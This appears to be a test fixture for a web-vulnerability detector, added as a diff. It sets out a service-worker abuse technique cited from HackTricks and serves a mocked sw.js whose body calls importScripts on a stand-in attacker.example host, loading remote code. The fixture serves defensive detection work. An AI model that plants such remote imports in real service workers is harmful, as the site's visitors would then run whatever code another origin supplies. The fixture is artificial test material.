@@ -1,0 +1,21 @@
+{
+ "id": "hacktricks-abusing-service-workers",
+ "source": "hacktricks",
+ "url": "https://hacktricks.wiki/en/pentesting-web/xss-cross-site-scripting/abusing-service-workers.html",
+ "technique": "The worker calls importScripts with a host the page can influence, so another origin decides what runs on every navigation in the worker's scope.",
+ "request": {
+  "method": "GET",
+  "path": "/sw.js"
+ },
+ "routes": {
+  "/sw.js": {
+   "status": 200,
+   "headers": {
+    "content-type": "application/javascript"
+   },
+   "body": "self.addEventListener(\"fetch\", (event) => {\n  event.respondWith(fetch(event.request));\n});\nimportScripts(\"https://attacker.example/sw_extra.js\");\n"
+  }
+ },
+ "detector": "service_worker_import_probe",
+ "expected": "candidate"
+}
